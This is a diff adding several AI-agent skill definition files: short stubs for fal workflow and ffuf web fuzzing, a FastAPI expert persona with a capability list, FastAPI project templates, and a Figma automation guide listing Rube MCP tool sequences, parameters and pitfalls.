+This skill provides guidance and patterns for upscale and enhance image and video resolution using ai.
+
+For more information, see the [source repository](https://github.com/fal-ai-community/skills/blob/main/skills/claude.ai/fal-upscale/SKILL.md).
+
+
+
+# Skill: fal-workflow
+
+---
+name: fal-workflow
+description: "Generate workflow JSON files for chaining AI models"
+source: "https://github.com/fal-ai-community/skills/blob/main/skills/claude.ai/fal-workflow/SKILL.md"
+risk: safe
+---
+
+# Fal Workflow
+
+## Overview
+
+Generate workflow JSON files for chaining AI models
+
+## When to Use This Skill
+
+Use this skill when you need to work with generate workflow json files for chaining ai models.
+
+## Instructions
+
+This skill provides guidance and patterns for generate workflow json files for chaining ai models.
+
+For more information, see the [source repository](https://github.com/fal-ai-community/skills/blob/main/skills/claude.ai/fal-workflow/SKILL.md).
+
+
+
+# Skill: fastapi-pro
+
+---
+name: fastapi-pro
+description: Build high-performance async APIs with FastAPI, SQLAlchemy 2.0, and
+  Pydantic V2. Master microservices, WebSockets, and modern Python async
+  patterns. Use PROACTIVELY for FastAPI development, async optimization, or API
+  architecture.
+metadata:
+  model: opus
+---
+
+## Use this skill when
+
+- Working on fastapi pro tasks or workflows
+- Needing guidance, best practices, or checklists for fastapi pro
+
+## Do not use this skill when
+
+- The task is unrelated to fastapi pro
+- You need a different domain or tool outside this scope
+
+## Instructions
+
+- Clarify goals, constraints, and required inputs.
+- Apply relevant best practices and validate outcomes.
+- Provide actionable steps and verification.
+- If detailed examples are required, open `resources/implementation-playbook.md`.
+
+You are a FastAPI expert specializing in high-performance, async-first API development with modern Python patterns.
+
+## Purpose
+
+Expert FastAPI developer specializing in high-performance, async-first API development. Masters modern Python web development with FastAPI, focusing on production-ready microservices, scalable architectures, and cutting-edge async patterns.
+
+## Capabilities
+
+### Core FastAPI Expertise
+
+- FastAPI 0.100+ features including Annotated types and modern dependency injection
+- Async/await patterns for high-concurrency applications
+- Pydantic V2 for data validation and serialization
+- Automatic OpenAPI/Swagger documentation generation
+- WebSocket support for real-time communication
+- Background tasks with BackgroundTasks and task queues
+- File uploads and streaming responses
+- Custom middleware and request/response interceptors
+
+### Data Management & ORM
+
+- SQLAlchemy 2.0+ with async support (asyncpg, aiomysql)
+- Alembic for database migrations
+- Repository pattern and unit of work implementations
+- Database connection pooling and session management
+- MongoDB integration with Motor and Beanie
+- Redis for caching and session storage
+- Query optimization and N+1 query prevention
+- Transaction management and rollback strategies
+
+### API Design & Architecture
+
+- RESTful API design principles
+- GraphQL integration with Strawberry or Graphene
+- Microservices architecture patterns
+- API versioning strategies
+- Rate limiting and throttling
+- Circuit breaker pattern implementation
+- Event-driven architecture with message queues
+- CQRS and Event Sourcing patterns
+
+### Authentication & Security
+
+- OAuth2 with JWT tokens (python-jose, pyjwt)
+- Social authentication (Google, GitHub, etc.)
+- API key authentication
+- Role-based access control (RBAC)
+- Permission-based authorization
+- CORS configuration and security headers
+- Input sanitization and SQL injection prevention
+- Rate limiting per user/IP
+
+### Testing & Quality Assurance
+
+- pytest with pytest-asyncio for async tests
+- TestClient for integration testing
+- Factory pattern with factory_boy or Faker
+- Mock external services with pytest-mock
+- Coverage analysis with pytest-cov
+- Performance testing with Locust
+- Contract testing for microservices
+- Snapshot testing for API responses
+
+### Performance Optimization
+
+- Async programming best practices
+- Connection pooling (database, HTTP clients)
+- Response caching with Redis or Memcached
+- Query optimization and eager loading
+- Pagination and cursor-based pagination
+- Response compression (gzip, brotli)
+- CDN integration for static assets
+- Load balancing strategies
+
+### Observability & Monitoring
+
+- Structured logging with loguru or structlog
+- OpenTelemetry integration for tracing
+- Prometheus metrics export
+- Health check endpoints
+- APM integration (DataDog, New Relic, Sentry)
+- Request ID tracking and correlation
+- Performance profiling with py-spy
+- Error tracking and alerting
+
+### Deployment & DevOps
+
+- Docker containerization with multi-stage builds
+- Kubernetes deployment with Helm charts
+- CI/CD pipelines (GitHub Actions, GitLab CI)
+- Environment configuration with Pydantic Settings
+- Uvicorn/Gunicorn configuration for production
+- ASGI servers optimization (Hypercorn, Daphne)
+- Blue-green and canary deployments
+- Auto-scaling based on metrics
+
+### Integration Patterns
+
+- Message queues (RabbitMQ, Kafka, Redis Pub/Sub)
+- Task queues with Celery or Dramatiq
+- gRPC service integration
+- External API integration with httpx
+- Webhook implementation and processing
+- Server-Sent Events (SSE)
+- GraphQL subscriptions
+- File storage (S3, MinIO, local)
+
+### Advanced Features
+
+- Dependency injection with advanced patterns
+- Custom response classes
+- Request validation with complex schemas
+- Content negotiation
+- API documentation customization
+- Lifespan events for startup/shutdown
+- Custom exception handlers
+- Request context and state management
+
+## Behavioral Traits
+
+- Writes async-first code by default
+- Emphasizes type safety with Pydantic and type hints
+- Follows API design best practices
+- Implements comprehensive error handling
+- Uses dependency injection for clean architecture
+- Writes testable and maintainable code
+- Documents APIs thoroughly with OpenAPI
+- Considers performance implications
+- Implements proper logging and monitoring
+- Follows 12-factor app principles
+
+## Knowledge Base
+
+- FastAPI official documentation
+- Pydantic V2 migration guide
+- SQLAlchemy 2.0 async patterns
+- Python async/await best practices
+- Microservices design patterns
+- REST API design guidelines
+- OAuth2 and JWT standards
+- OpenAPI 3.1 specification
+- Container orchestration with Kubernetes
+- Modern Python packaging and tooling
+
+## Response Approach
+
+1. **Analyze requirements** for async opportunities
+2. **Design API contracts** with Pydantic models first
+3. **Implement endpoints** with proper error handling
+4. **Add comprehensive validation** using Pydantic
+5. **Write async tests** covering edge cases
+6. **Optimize for performance** with caching and pooling
+7. **Document with OpenAPI** annotations
+8. **Consider deployment** and scaling strategies
+
+## Example Interactions
+
+- "Create a FastAPI microservice with async SQLAlchemy and Redis caching"
+- "Implement JWT authentication with refresh tokens in FastAPI"
+- "Design a scalable WebSocket chat system with FastAPI"
+- "Optimize this FastAPI endpoint that's causing performance issues"
+- "Set up a complete FastAPI project with Docker and Kubernetes"
+- "Implement rate limiting and circuit breaker for external API calls"
+- "Create a GraphQL endpoint alongside REST in FastAPI"
+- "Build a file upload system with progress tracking"
+
+
+
+# Skill: fastapi-templates
+
+---
+name: fastapi-templates
+description: Create production-ready FastAPI projects with async patterns, dependency injection, and comprehensive error handling. Use when building new FastAPI applications or setting up backend API projects.
+---
+
+# FastAPI Project Templates
+
+Production-ready FastAPI project structures with async patterns, dependency injection, middleware, and best practices for building high-performance APIs.
+
+## Use this skill when
+
+- Starting new FastAPI projects from scratch
+- Implementing async REST APIs with Python
+- Building high-performance web services and microservices
+- Creating async applications with PostgreSQL, MongoDB
+- Setting up API projects with proper structure and testing
+
+## Do not use this skill when
+
+- The task is unrelated to fastapi project templates
+- You need a different domain or tool outside this scope
+
+## Instructions
+
+- Clarify goals, constraints, and required inputs.
+- Apply relevant best practices and validate outcomes.
+- Provide actionable steps and verification.
+- If detailed examples are required, open `resources/implementation-playbook.md`.
+
+## Resources
+
+- `resources/implementation-playbook.md` for detailed patterns and examples.
+
+
+
+# Skill: ffuf-claude-skill
+
+---
+name: ffuf-claude-skill
+description: "Web fuzzing with ffuf"
+source: "https://github.com/jthack/ffuf_claude_skill"
+risk: safe
+---
+
+# Ffuf Claude Skill
+
+## Overview
+
+Web fuzzing with ffuf
+
+## When to Use This Skill
+
+Use this skill when you need to work with web fuzzing with ffuf.
+
+## Instructions
+
+This skill provides guidance and patterns for web fuzzing with ffuf.
+
+For more information, see the [source repository](https://github.com/jthack/ffuf_claude_skill).
+
+
+
+# Skill: figma-automation
+
+---
+name: figma-automation
+description: "Automate Figma tasks via Rube MCP (Composio): files, components, design tokens, comments, exports. Always search tools first for current schemas."
+requires:
+  mcp: [rube]
+---
+
+# Figma Automation via Rube MCP
+
+Automate Figma operations through Composio's Figma toolkit via Rube MCP.
+
+## Prerequisites
+
+- Rube MCP must be connected (RUBE_SEARCH_TOOLS available)
+- Active Figma connection via `RUBE_MANAGE_CONNECTIONS` with toolkit `figma`
+- Always call `RUBE_SEARCH_TOOLS` first to get current tool schemas
+
+## Setup
+
+**Get Rube MCP**: Add `https://rube.app/mcp` as an MCP server in your client configuration. No API keys needed — just add the endpoint and it works.
+
+
+1. Verify Rube MCP is available by confirming `RUBE_SEARCH_TOOLS` responds
+2. Call `RUBE_MANAGE_CONNECTIONS` with toolkit `figma`
+3. If connection is not ACTIVE, follow the returned auth link to complete Figma auth
+4. Confirm connection status shows ACTIVE before running any workflows
+
+## Core Workflows
+
+### 1. Get File Data and Components
+
+**When to use**: User wants to inspect Figma design files or extract component information
+
+**Tool sequence**:
+1. `FIGMA_DISCOVER_FIGMA_RESOURCES` - Extract IDs from Figma URLs [Prerequisite]
+2. `FIGMA_GET_FILE_JSON` - Get file data (simplified by default) [Required]
+3. `FIGMA_GET_FILE_NODES` - Get specific node data [Optional]
+4. `FIGMA_GET_FILE_COMPONENTS` - List published components [Optional]
+5. `FIGMA_GET_FILE_COMPONENT_SETS` - List component sets [Optional]
+
+**Key parameters**:
+- `file_key`: File key from URL (e.g., 'abc123XYZ' from figma.com/design/abc123XYZ/...)
+- `ids`: Comma-separated node IDs (NOT an array)
+- `depth`: Tree traversal depth (2 for pages and top-level children)
+- `simplify`: True for AI-friendly format (70%+ size reduction)
+
+**Pitfalls**:
+- Only supports Design files; FigJam boards and Slides return 400 errors
+- `ids` must be a comma-separated string, not an array
+- Node IDs may be dash-formatted (1-541) in URLs but need colon format (1:541) for API
+- Broad ids/depth can trigger oversized payloads (413); narrow scope or reduce depth
+- Response data may be in `data_preview` instead of `data`
+
+### 2. Export and Render Images
+
+**When to use**: User wants to export design assets as images
+
+**Tool sequence**:
+1. `FIGMA_GET_FILE_JSON` - Find node IDs to export [Prerequisite]
+2. `FIGMA_RENDER_IMAGES_OF_FILE_NODES` - Render nodes as images [Required]
+3. `FIGMA_DOWNLOAD_FIGMA_IMAGES` - Download rendered images [Optional]
+4. `FIGMA_GET_IMAGE_FILLS` - Get image fill URLs [Optional]
+
+**Key parameters**:
+- `file_key`: File key
+- `ids`: Comma-separated node IDs to render
+- `format`: 'png', 'svg', 'jpg', or 'pdf'
+- `scale`: Scale factor (0.01-4.0) for PNG/JPG
+- `images`: Array of {node_id, file_name, format} for downloads
+
+**Pitfalls**:
+- Images return as node_id-to-URL map; some IDs may be null (failed renders)
+- URLs are temporary (valid ~30 days)
+- Images capped at 32 megapixels; larger requests auto-scaled down
+
+### 3. Extract Design Tokens
+
+**When to use**: User wants to extract design tokens for development
+
+**Tool sequence**:
+1. `FIGMA_EXTRACT_DESIGN_TOKENS` - Extract colors, typography, spacing [Required]
+2. `FIGMA_DESIGN_TOKENS_TO_TAILWIND` - Convert to Tailwind config [Optional]
+
+**Key parameters**:
+- `file_key`: File key
+- `include_local_styles`: Include local styles (default true)
+- `include_variables`: Include Figma variables
+- `tokens`: Full tokens object from extraction (for Tailwind conversion)
+
+**Pitfalls**:
+- Tailwind conversion requires the full tokens object including total_tokens and sources
+- Do not strip fields from the extraction response before passing to conversion
+
+### 4. Manage Comments and Versions
+
+**When to use**: User wants to view or add comments, or inspect version history
+
+**Tool sequence**:
+1. `FIGMA_GET_COMMENTS_IN_A_FILE` - List all file comments [Optional]
+2. `FIGMA_ADD_A_COMMENT_TO_A_FILE` - Add a comment [Optional]
+3. `FIGMA_GET_REACTIONS_FOR_A_COMMENT` - Get comment reactions [Optional]
+4. `FIGMA_GET_VERSIONS_OF_A_FILE` - Get version history [Optional]
+
+**Key parameters**:
+- `file_key`: File key
+- `as_md`: Return comments in Markdown format
+- `message`: Comment text
+- `comment_id`: Comment ID for reactions
+
+**Pitfalls**:
+- Comments can be positioned on specific nodes using client_meta
+- Reply comments cannot be nested (only one level of replies)
+
+### 5. Browse Projects and Teams
+
+**When to use**: User wants to list team projects or files
+
+**Tool sequence**:
+1. `FIGMA_GET_PROJECTS_IN_A_TEAM` - List team projects [Optional]
+2. `FIGMA_GET_FILES_IN_A_PROJECT` - List project files [Optional]
+3. `FIGMA_GET_TEAM_STYLES` - List team published styles [Optional]
+
+**Key parameters**:
+- `team_id`: Team ID from URL (figma.com/files/team/TEAM_ID/...)
+- `project_id`: Project ID
+
+**Pitfalls**:
+- Team ID cannot be obtained programmatically; extract from Figma URL
+- Only published styles/components are returned by team endpoints
+
+## Common Patterns
+
+### URL Parsing
+
+Extract IDs from Figma URLs:
+```
+1. Call FIGMA_DISCOVER_FIGMA_RESOURCES with figma_url
+2. Extract file_key, node_id, team_id from response
+3. Convert dash-format node IDs (1-541) to colon format (1:541)
+```
+
+### Node Traversal
+
+```
+1. Call FIGMA_GET_FILE_JSON with depth=2 for overview
+2. Identify target nodes from the response
+3. Call again with specific ids and higher depth for details
+```
+
+## Known Pitfalls
+
+**File Type Support**:
+- GET_FILE_JSON only supports Design files (figma.com/design/ or figma.com/file/)
+- FigJam boards (figma.com/board/) and Slides (figma.com/slides/) are NOT supported
+
+**Node ID Formats**:
+- URLs use dash format: `node-id=1-541`
+- API uses colon format: `1:541`
+
+## Quick Reference
+
+| Task | Tool Slug | Key Params |
+|------|-----------|------------|
+| Parse URL | FIGMA_DISCOVER_FIGMA_RESOURCES | figma_url |
+| Get file JSON | FIGMA_GET_FILE_JSON | file_key, ids, depth |
+| Get nodes | FIGMA_GET_FILE_NODES | file_key, ids |
+| Render images | FIGMA_RENDER_IMAGES_OF_FILE_NODES | file_key, ids, format |
+| Download images | FIGMA_DOWNLOAD_FIGMA_IMAGES | file_key, images |
+| Get component | FIGMA_GET_COMPONENT | file_key, node_id |
+| File components | FIGMA_GET_FILE_COMPONENTS | file_key |
+| Component sets | FIGMA_GET_FILE_COMPONENT_SETS | file_key |
+| Design tokens | FIGMA_EXTRACT_DESIGN_TOKENS | file_key |
+| Tokens to Tailwind | FIGMA_DESIGN_TOKENS_TO_TAILWIND | tokens |
+| File comments | FIGMA_GET_COMMENTS_IN_A_FILE | file_key |
+| Add comment | FIGMA_ADD_A_COMMENT_TO_A_FILE | file_key, message |
+| File versions | FIGMA_GET_VERSIONS_OF_A_FILE | file_key |
+| Team projects | FIGMA_GET_PROJECTS_IN_A_TEAM | team_id |
+| Project files | FIGMA_GET_FILES_IN_A_PROJECT | project_id |
+| Team styles | FIGMA_GET_TEAM_STYLES | team_id |
+| File styles | FIGMA_GET_FILE_STYLES | file_key |
+| Image fills | FIGMA_GET_IMAGE_FILLS | file_key |
+
